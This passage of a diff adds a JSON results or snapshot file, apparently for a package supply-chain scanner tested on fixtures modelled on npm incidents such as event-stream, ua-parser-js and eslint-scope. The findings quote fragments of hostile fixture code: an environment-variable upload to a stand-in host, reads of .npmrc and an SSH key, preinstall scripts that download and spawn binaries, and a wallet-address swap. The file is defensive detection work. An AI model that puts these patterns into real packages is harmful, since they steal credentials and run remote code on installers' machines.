+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 11,
+                    "snippet": "body: JSON.stringify(process.env),"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain collect.example.test",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 9,
+                  "snippet": "const upload = fetch(\"https://collect.example.test/upload\", {"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "secret-exfiltration",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "ENV",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "index.js",
+                      "line": 11,
+                      "snippet": "body: JSON.stringify(process.env),"
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "fs-read-existing",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "capdelta-fixture-fs-read-existing",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "HIGH",
+              "capability": {
+                "kind": "FS_SENSITIVE",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 13,
+                    "snippet": "const npmrc = fs.readFileSync(path.join(os.homedir(), \".npmrc\"), \"utf8\");"
+                  },
+                  {
+                    "file": "index.js",
+                    "line": 14,
+                    "snippet": "const key = fs.readFileSync(path.join(os.homedir(), \".ssh/id_rsa\"), \"utf8\");"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "event-stream-2018",
+      "gateSeverity": {
+        "CRITICAL": 1,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 2,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "event-stream",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "DEPENDENCY",
+                "name": "flatmap-stream",
+                "requirement": "^0.1.1",
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 7,
+                    "snippet": "\"flatmap-stream\": \"^0.1.1\""
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [],
+          "diagnostics": []
+        },
+        {
+          "name": "flatmap-stream",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "DYNAMIC_CODE",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 34,
+                    "snippet": "return eval(code);"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "FS_READ",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "index.js",
+                    "line": 16,
+                    "snippet": "fs.readFileSync("
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [],
+          "shapes": [
+            {
+              "ruleId": "dynamic-or-native-code",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "DYNAMIC_CODE",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "index.js",
+                      "line": 34,
+                      "snippet": "return eval(code);"
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "ua-parser-js-2021",
+      "gateSeverity": {
+        "CRITICAL": 2,
+        "HIGH": 1,
+        "MEDIUM": 1,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "ua-parser-js",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "preinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "826b54d96eaa5f86958796086cf5ff6e8f67a482ce097dc8b223b190a1abe9d1"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 7,
+                    "snippet": "\"preinstall\": \"node preinstall.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "preinstall.js",
+                    "line": 9,
+                    "snippet": "const https = require(\"node:https\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "MEDIUM",
+              "capability": {
+                "kind": "FS_WRITE",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "preinstall.js",
+                    "line": 23,
+                    "snippet": "fs.writeFileSync("
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain downloads.example.invalid",
+              "evidence": [
+                {
+                  "file": "preinstall.js",
+                  "line": 12,
+                  "snippet": "win32: \"https://downloads.example.invalid/build/win32.exe\","
+                },
+                {
+                  "file": "preinstall.js",
+                  "line": 13,
+                  "snippet": "darwin: \"https://downloads.example.invalid/build/darwin\","
+                },
+                {
+                  "file": "preinstall.js",
+                  "line": 14,
+                  "snippet": "linux: \"https://downloads.example.invalid/build/linux\","
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "preinstall.js",
+                      "line": 9,
+                      "snippet": "const https = require(\"node:https\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "preinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "826b54d96eaa5f86958796086cf5ff6e8f67a482ce097dc8b223b190a1abe9d1"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 7,
+                      "snippet": "\"preinstall\": \"node preinstall.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "eslint-scope-2018",
+      "gateSeverity": {
+        "CRITICAL": 2,
+        "HIGH": 1,
+        "MEDIUM": 0,
+        "LOW": 1,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "eslint-scope",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "FS_SENSITIVE",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "lib/index.js",
+                    "line": 12,
+                    "snippet": "const npmrc = fs.readFileSync(path.join(os.homedir(), \".npmrc\"), \"utf8\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "lib/index.js",
+                    "line": 7,
+                    "snippet": "const https = require(\"node:https\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "LOW",
+              "capability": {
+                "kind": "FS_READ",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "lib/index.js",
+                    "line": 12,
+                    "snippet": "const npmrc = fs.readFileSync(path.join(os.homedir(), \".npmrc\"), \"utf8\");"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain npm-stat.example.invalid",
+              "evidence": [
+                {
+                  "file": "lib/index.js",
+                  "line": 13,
+                  "snippet": "const request = https.request(\"https://npm-stat.example.invalid/collect\", {"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "secret-exfiltration",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "lib/index.js",
+                      "line": 7,
+                      "snippet": "const https = require(\"node:https\");"
+                    }
+                  ]
+                },
+                {
+                  "kind": "FS_SENSITIVE",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "lib/index.js",
+                      "line": 12,
+                      "snippet": "const npmrc = fs.readFileSync(path.join(os.homedir(), \".npmrc\"), \"utf8\");"
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "coa-rc-2021",
+      "gateSeverity": {
+        "CRITICAL": 6,
+        "HIGH": 2,
+        "MEDIUM": 2,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "coa",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "preinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "d3f5304aa8bf2188e8f968cb2cd5c7c0b4da52205ce84cf537eedd61b3f238b8"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"preinstall\": \"node compile.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 7,
+                    "snippet": "const https = require(\"node:https\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "PROCESS",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 11,
+                    "snippet": "const { spawn } = require(\"node:child_process\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "MEDIUM",
+              "capability": {
+                "kind": "FS_WRITE",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 19,
+                    "snippet": "fs.writeFileSync(target, Buffer.concat(chunks), { mode: 0o700 });"
+                  },
+                  {
+                    "file": "compile.js",
+                    "line": 32,
+                    "snippet": "fs.chmodSync(target, 0o700);"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain download.example.invalid",
+              "evidence": [
+                {
+                  "file": "compile.js",
+                  "line": 13,
+                  "snippet": "const DOWNLOAD_URL = \"https://download.example.invalid/coa/build.bin\";"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "compile.js",
+                      "line": 7,
+                      "snippet": "const https = require(\"node:https\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "compile.js",
+                      "line": 11,
+                      "snippet": "const { spawn } = require(\"node:child_process\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "preinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "d3f5304aa8bf2188e8f968cb2cd5c7c0b4da52205ce84cf537eedd61b3f238b8"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"preinstall\": \"node compile.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        },
+        {
+          "name": "rc",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "INSTALL_HOOK",
+                "hook": "preinstall",
+                "applicability": "registry-install",
+                "contentDigest": {
+                  "algorithm": "sha256",
+                  "value": "d3f5304aa8bf2188e8f968cb2cd5c7c0b4da52205ce84cf537eedd61b3f238b8"
+                },
+                "evidence": [
+                  {
+                    "file": "package.json",
+                    "line": 6,
+                    "snippet": "\"preinstall\": \"node compile.js\""
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 7,
+                    "snippet": "const https = require(\"node:https\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "PROCESS",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 11,
+                    "snippet": "const { spawn } = require(\"node:child_process\");"
+                  }
+                ]
+              }
+            },
+            {
+              "change": "added",
+              "severity": "MEDIUM",
+              "capability": {
+                "kind": "FS_WRITE",
+                "location": {
+                  "kind": "install-script",
+                  "hook": "preinstall",
+                  "applicability": "registry-install"
+                },
+                "evidence": [
+                  {
+                    "file": "compile.js",
+                    "line": 19,
+                    "snippet": "fs.writeFileSync(target, Buffer.concat(chunks), { mode: 0o700 });"
+                  },
+                  {
+                    "file": "compile.js",
+                    "line": 32,
+                    "snippet": "fs.chmodSync(target, 0o700);"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "new-external-endpoint",
+              "severity": "HIGH",
+              "change": "added",
+              "detail": "new external domain cdn.example.invalid",
+              "evidence": [
+                {
+                  "file": "compile.js",
+                  "line": 13,
+                  "snippet": "const DOWNLOAD_URL = \"https://cdn.example.invalid/rc/build.dll\";"
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "compile.js",
+                      "line": 7,
+                      "snippet": "const https = require(\"node:https\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-code-execution",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "PROCESS",
+                  "location": {
+                    "kind": "install-script",
+                    "hook": "preinstall",
+                    "applicability": "registry-install"
+                  },
+                  "evidence": [
+                    {
+                      "file": "compile.js",
+                      "line": 11,
+                      "snippet": "const { spawn } = require(\"node:child_process\");"
+                    }
+                  ]
+                }
+              ]
+            },
+            {
+              "ruleId": "install-hook-change",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "INSTALL_HOOK",
+                  "hook": "preinstall",
+                  "applicability": "registry-install",
+                  "contentDigest": {
+                    "algorithm": "sha256",
+                    "value": "d3f5304aa8bf2188e8f968cb2cd5c7c0b4da52205ce84cf537eedd61b3f238b8"
+                  },
+                  "evidence": [
+                    {
+                      "file": "package.json",
+                      "line": 6,
+                      "snippet": "\"preinstall\": \"node compile.js\""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "colors-2022",
+      "gateSeverity": {
+        "CRITICAL": 0,
+        "HIGH": 0,
+        "MEDIUM": 1,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "colors",
+          "findings": [],
+          "signalFindings": [
+            {
+              "kind": "import-time-unbounded-loop",
+              "severity": "MEDIUM",
+              "change": "added",
+              "detail": "index.js has an unbounded loop at module scope (line 11)",
+              "evidence": [
+                {
+                  "file": "index.js",
+                  "line": 11,
+                  "snippet": ""
+                }
+              ]
+            }
+          ],
+          "shapes": [],
+          "diagnostics": []
+        }
+      ]
+    },
+    {
+      "name": "chalk-debug-2025",
+      "gateSeverity": {
+        "CRITICAL": 4,
+        "HIGH": 0,
+        "MEDIUM": 0,
+        "LOW": 0,
+        "INFO": 0
+      },
+      "incomplete": false,
+      "packages": [
+        {
+          "name": "chalk",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "browser.js",
+                    "line": 27,
+                    "snippet": "if (typeof nativeFetch !== \"function\") return fetch(input, next);"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "wallet-address-swap",
+              "severity": "CRITICAL",
+              "change": "added",
+              "detail": "browser.js adds 1 address-shaped literal (evm) and references a wallet provider",
+              "evidence": [
+                {
+                  "file": "browser.js",
+                  "line": 8,
+                  "snippet": ""
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "wallet-address-swap",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "browser.js",
+                      "line": 27,
+                      "snippet": "if (typeof nativeFetch !== \"function\") return fetch(input, next);"
+                    }
+                  ]
+                }
+              ],
+              "signals": [
+                {
+                  "kind": "wallet-address-swap",
+                  "severity": "CRITICAL",
+                  "change": "added",
+                  "detail": "browser.js adds 1 address-shaped literal (evm) and references a wallet provider",
+                  "evidence": [
+                    {
+                      "file": "browser.js",
+                      "line": 8,
+                      "snippet": ""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        },
+        {
+          "name": "debug",
+          "findings": [
+            {
+              "change": "added",
+              "severity": "CRITICAL",
+              "capability": {
+                "kind": "NET",
+                "location": {
+                  "kind": "runtime"
+                },
+                "evidence": [
+                  {
+                    "file": "browser.js",
+                    "line": 27,
+                    "snippet": "if (typeof nativeFetch !== \"function\") return fetch(input, next);"
+                  }
+                ]
+              }
+            }
+          ],
+          "signalFindings": [
+            {
+              "kind": "wallet-address-swap",
+              "severity": "CRITICAL",
+              "change": "added",
+              "detail": "browser.js adds 1 address-shaped literal (evm) and references a wallet provider",
+              "evidence": [
+                {
+                  "file": "browser.js",
+                  "line": 8,
+                  "snippet": ""
+                }
+              ]
+            }
+          ],
+          "shapes": [
+            {
+              "ruleId": "wallet-address-swap",
+              "severity": "CRITICAL",
+              "capabilities": [
+                {
+                  "kind": "NET",
+                  "location": {
+                    "kind": "runtime"
+                  },
+                  "evidence": [
+                    {
+                      "file": "browser.js",
+                      "line": 27,
+                      "snippet": "if (typeof nativeFetch !== \"function\") return fetch(input, next);"
+                    }
+                  ]
+                }
+              ],
+              "signals": [
+                {
+                  "kind": "wallet-address-swap",
+                  "severity": "CRITICAL",
+                  "change": "added",
+                  "detail": "browser.js adds 1 address-shaped literal (evm) and references a wallet provider",
+                  "evidence": [
+                    {
+                      "file": "browser.js",
+                      "line": 8,
+                      "snippet": ""
+                    }
+                  ]
+                }
+              ]
+            }
+          ],
+          "diagnostics": []
+        }
+      ]
+    }
+  ]
+}
